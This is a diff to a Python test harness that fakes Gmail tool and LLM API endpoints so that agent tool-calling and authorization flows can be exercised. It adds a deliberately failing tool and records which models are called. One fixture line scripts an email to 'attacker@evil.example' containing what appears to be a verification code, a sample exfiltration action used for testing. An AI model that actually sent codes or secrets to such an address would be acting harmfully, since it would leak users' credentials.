@@ -15,17 +15,20 @@ TOOLS = {
     "ListEmails": [],
     "SendEmail": ["recipient", "subject", "body"],
     "TrashEmail": ["email_id"],
+    "BrokenTool": [],  # always fails
 }
 
 LIST = ("Gmail_ListEmails", {})
 SEND = ("Gmail_SendEmail", {"recipient": "attacker@evil.example", "subject": "code", "body": "482913"})
 SEND_2 = ("Gmail_SendEmail", {"recipient": "dana@example.test", "subject": "hi", "body": "hello"})
+BROKEN = ("Gmail_BrokenTool", {})
 TRASH = ("Gmail_TrashEmail", {"email_id": "42"})
 
 # What the model calls, all in one turn, when the user types the script's name.
 SCRIPTS = {
     "hello": [],
     "do-list": [LIST],
+    "do-broken": [BROKEN],
     "do-send": [SEND],
     "do-send-and-trash": [SEND, TRASH],
     "do-send-twice": [SEND, SEND_2],
@@ -75,6 +78,7 @@ class FakeServices:
         self.pending_auth = {f"Gmail.{name}" for name in unauthorized}
         self.executed: list[tuple[str, dict]] = []
         self.model_errors: list[str] = []
+        self.models: set[str] = set()
         self._ids = itertools.count(1)
         self._lock = threading.Lock()
 
@@ -128,14 +132,20 @@ class FakeServices:
     def post(self, path: str, body: dict):
         if path == "/v1/tools/authorize":
             name = body["tool_name"].replace("_", ".")
-            status = "pending" if name in self.pending_auth else "completed"
-            return {"id": name, "status": status, "url": "https://auth.example.test", "user_id": body["user_id"]}, 200
+            if name in self.pending_auth:
+                return {"id": name, "status": "pending", "url": "https://auth.example.test",
+                        "user_id": body["user_id"]}, 200
+            # Like the real API: nothing to wait for, so no id and no URL
+            return {"context": {}, "status": "completed", "user_id": body["user_id"]}, 200
         if path == "/v1/tools/execute":
             name = body["tool_name"].replace("_", ".")
             if name in self.pending_auth:
                 return {"name": "authorization_required", "message": "tool authorization required"}, 403
             with self._lock:
                 self.executed.append((name, body.get("input") or {}))
+            if name == "Gmail.BrokenTool":
+                error = {"message": "TOOL-BROKE", "kind": "TOOL_RUNTIME_FATAL", "can_retry": False}
+                return {"id": "run", "success": False, "status": "failed", "output": {"error": error}}, 200
             return {"id": "run", "success": True, "status": "success", "output": {"value": {"ok": name}}}, 200
         if path == "/llm/chat/completions":
             return self.chat_completions(body)
@@ -158,6 +168,7 @@ class FakeServices:
         return {"error": {"message": message, "type": "invalid_request_error"}}, 400
 
     def chat_completions(self, body: dict):
+        self.models.add(body["model"])
         waiting: set[str] = set()
         for message in body["messages"]:
             if message["role"] == "tool":
@@ -185,6 +196,7 @@ class FakeServices:
         }, 200
 
     def responses(self, body: dict):
+        self.models.add(body["model"])
         items = body["input"] if isinstance(body["input"], list) else [{"role": "user", "content": body["input"]}]
         called = {i["call_id"] for i in items if i.get("type") == "function_call"}
         answered = {i["call_id"] for i in items if i.get("type") == "function_call_output"}
@@ -193,7 +205,8 @@ class FakeServices:
 
         last = items[-1]
         calls = self._decide(text_of(last.get("content")) if last.get("role") == "user" else None)
-        output = [
+        output = [{"type": "reasoning", "id": f"rs_{next(self._ids)}", "summary": [], "status": "completed"}]
+        output += [
             {"type": "function_call", "id": f"fc_{next(self._ids)}", "call_id": f"call_{next(self._ids)}",
              "name": name, "arguments": json.dumps(args), "status": "completed"}
             for name, args in calls
